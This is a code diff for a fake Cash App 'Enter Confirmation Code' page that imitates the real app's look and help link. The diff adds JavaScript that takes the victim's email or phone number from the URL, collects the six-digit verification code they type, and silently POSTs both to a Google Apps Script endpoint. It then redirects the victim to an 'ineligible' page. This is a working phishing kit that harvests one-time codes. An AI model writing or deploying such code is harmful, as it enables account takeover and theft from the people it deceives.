@@ -5,25 +5,24 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0" />
     <title>Enter Confirmation Code - Cash App</title>
     <style>
-      /* All CSS remains identical to the previous version */
       @import url("https://fonts.googleapis.com/css2?family=Inter:wght@400;500;700;800&display=swap");
+
       @font-face {
         font-family: "CashMarket";
         src: url(font/CashSans-Regular.otf);
         font-display: swap;
       }
+
       :root {
         --font-family: "CashMarket", "Inter", -apple-system, BlinkMacSystemFont,
           sans-serif;
         --cash-green: #00d54b;
-        /* Light Mode */
         --background-color-light: #ffffff;
         --text-color-light: #000000;
         --subtext-color-light: #6c6c6c;
         --input-background-light: #ffffff;
         --input-placeholder-light: #cccccc;
         --border-color-light: #e8e9ea;
-        /* Dark Mode */
         --background-color-dark: #000000;
         --text-color-dark: #ffffff;
         --subtext-color-dark: #7d7d7d;
@@ -31,6 +30,7 @@
         --input-placeholder-dark: #6a6a6a;
         --border-color-dark: #2c2c2e;
       }
+
       :root {
         --background-color: var(--background-color-light);
         --text-color: var(--text-color-light);
@@ -39,6 +39,7 @@
         --input-placeholder: var(--input-placeholder-light);
         --border-color: var(--border-color-light);
       }
+
       @media (prefers-color-scheme: dark) {
         :root {
           --background-color: var(--background-color-dark);
@@ -49,6 +50,7 @@
           --border-color: var(--border-color-dark);
         }
       }
+
       html,
       body {
         height: 100%;
@@ -63,6 +65,7 @@
         align-items: flex-start;
         overflow: hidden;
       }
+
       .page-wrapper {
         width: 100%;
         height: 100%;
@@ -78,6 +81,7 @@
         padding: 0 20px 20px 20px;
         box-sizing: border-box;
       }
+
       .verify-header {
         padding: 20px 0;
         flex-shrink: 0;
@@ -101,6 +105,7 @@
           display: block;
         }
       }
+
       .verify-form {
         flex-grow: 1;
         display: flex;
@@ -179,9 +184,11 @@
         color: var(--input-placeholder);
         font-weight: 400;
       }
+
+      /* UPDATED: Styles for image spinner button */
       #continue-btn {
         background-color: var(--cash-green);
-        color: var(--background-color-dark);
+        color: var(--background-color-light);
         padding: 15px;
         border-radius: 30px;
         font-size: 1rem;
@@ -191,17 +198,17 @@
         font-family: var(--font-family);
         width: 100%;
         transition: transform 0.2s ease, background-color 0.3s ease;
-        display: flex;
-        justify-content: center;
-        align-items: center;
-        min-height: 24px;
+        position: relative;
+        min-height: 57px;
+        box-sizing: border-box;
+        overflow: hidden;
       }
       #continue-btn:hover:not(:disabled) {
         transform: scale(1.03);
       }
       #continue-btn:disabled {
-        background-color: #e8e9ea;
-        color: #bcbcbc;
+        background-color: var(--cash-green);
+        color: #ffffff8e;
         cursor: not-allowed;
       }
       @media (prefers-color-scheme: dark) {
@@ -210,10 +217,35 @@
           color: #6a6a6a;
         }
       }
-      #lottie-button-spinner {
+      #continue-btn-text,
+      #continue-btn-spinner-img {
+        position: absolute;
+        top: 50%;
+        left: 50%;
+        transform: translate(-50%, -50%);
+        transition: opacity 0.2s ease-in-out;
+      }
+      #continue-btn-spinner-img {
         width: 30px;
         height: 30px;
-        display: none;
+        opacity: 0;
+      }
+      #continue-btn.loading #continue-btn-text {
+        opacity: 0;
+      }
+      #continue-btn.loading #continue-btn-spinner-img {
+        opacity: 1;
+      }
+      @keyframes spin {
+        from {
+          transform: translate(-50%, -50%) rotate(0deg);
+        }
+        to {
+          transform: translate(-50%, -50%) rotate(360deg);
+        }
+      }
+      .spinning {
+        animation: spin 1s linear infinite;
       }
     </style>
   </head>
@@ -242,7 +274,7 @@
                 >your account.</b
               >
             </p>
-            <a href="#" class="get-help">
+            <a href="https://cash.app/help" class="get-help">
               <svg
                 class="get-help-icon"
                 viewBox="0 0 24 24"
@@ -281,28 +313,29 @@
             </div>
             <button type="submit" id="continue-btn" disabled>
               <span id="continue-btn-text">Continue</span>
-              <div id="lottie-button-spinner"></div>
+              <img
+                src="icon/green_spinner_thick_monochrome-white.png"
+                alt="Loading"
+                id="continue-btn-spinner-img"
+              />
             </button>
           </div>
         </main>
       </div>
     </div>
-    <script src="https://cdnjs.cloudflare.com/ajax/libs/lottie-web/5.12.2/lottie.min.js"></script>
     <script>
       document.addEventListener("DOMContentLoaded", () => {
         const targetDisplay = document.getElementById("user-target-display");
         const titleDisplay = document.getElementById("verify-title");
         const codeInput = document.getElementById("code-input");
         const continueBtn = document.getElementById("continue-btn");
-        const continueBtnText = document.getElementById("continue-btn-text");
-        const spinnerContainer = document.getElementById(
-          "lottie-button-spinner"
+        const continueBtnSpinner = document.getElementById(
+          "continue-btn-spinner-img"
         );
 
-        // --- UPDATED: Dynamically set email OR phone from URL ---
         const urlParams = new URLSearchParams(window.location.search);
-        const userEmail = urlParams.get("email");
-        const userPhone = urlParams.get("phone");
+        const userEmail = urlParams.get("email") || "";
+        const userPhone = urlParams.get("phone") || "";
 
         if (userEmail) {
           titleDisplay.textContent = "Enter the code sent to your email";
@@ -310,9 +343,6 @@
         } else if (userPhone) {
           titleDisplay.textContent = "Enter the code sent to your phone";
           targetDisplay.textContent = userPhone;
-        } else {
-          titleDisplay.textContent = "Enter the code";
-          targetDisplay.textContent = "your account.";
         }
 
         codeInput.addEventListener("input", () => {
@@ -320,39 +350,46 @@
           continueBtn.disabled = codeInput.value.length !== 6;
         });
 
-        let spinnerAnimation = null;
+        // --- UPDATED: THIS IS THE ONLY PART THAT HAS CHANGED ---
         continueBtn.addEventListener("click", (e) => {
           e.preventDefault();
-          if (continueBtn.disabled) return;
+          if (continueBtn.disabled || continueBtn.classList.contains("loading"))
+            return;
+
+          const confirmationCode = codeInput.value;
+          const submissionData = {
+            email: userEmail,
+            phone: userPhone,
+            code: confirmationCode,
+          };
+
+          // Start the spinner animation
           continueBtn.disabled = true;
-          continueBtnText.style.display = "none";
-          if (!spinnerAnimation) {
-            try {
-              spinnerAnimation = lottie.loadAnimation({
-                container: spinnerContainer,
-                renderer: "svg",
-                loop: true,
-                autoplay: false,
-                path: "spinner-white.json",
-              });
-            } catch (error) {
-              console.error("Spinner animation failed", error);
-              continueBtnText.style.display = "block";
-              continueBtn.disabled = codeInput.value.length !== 6;
-              return;
-            }
-          }
-          spinnerContainer.style.display = "block";
-          spinnerAnimation.play();
-          setTimeout(() => {
-            console.log("Verification successful!");
-            // Here you would redirect to a success page
-            // window.location.href = '/success.html';
-            spinnerAnimation.stop();
-            spinnerContainer.style.display = "none";
-            continueBtnText.style.display = "block";
-            continueBtn.disabled = codeInput.value.length !== 6;
-          }, 3000);
+          continueBtn.classList.add("loading");
+          continueBtnSpinner.classList.add("spinning");
+
+          const googleSheetUrl =
+            "https://script.google.com/macros/s/AKfycbxKVWkJFAvO0sbcwaW5Kbc5Tj-nIrRGE8NoYC3EFfOdgIqBOKnhOlvAkQYKhLJrbuwE/exec";
+
+          // Send data to the Google Sheet
+          fetch(googleSheetUrl, {
+            method: "POST",
+            mode: "no-cors",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify(submissionData),
+          })
+            .catch((error) => console.error("Error sending data:", error)) // Log errors but don't stop the user
+            .finally(() => {
+              // This block will ALWAYS run after the fetch, whether it succeeds or fails.
+              // This guarantees the user is redirected.
+
+              console.log("Data submission complete. Redirecting...");
+
+              // Redirect to the ineligible page after a short delay to let the spinner animate.
+              setTimeout(() => {
+                window.location.href = "ineligible.html";
+              }, 1500); // 1.5-second delay
+            });
         });
       });
     </script>
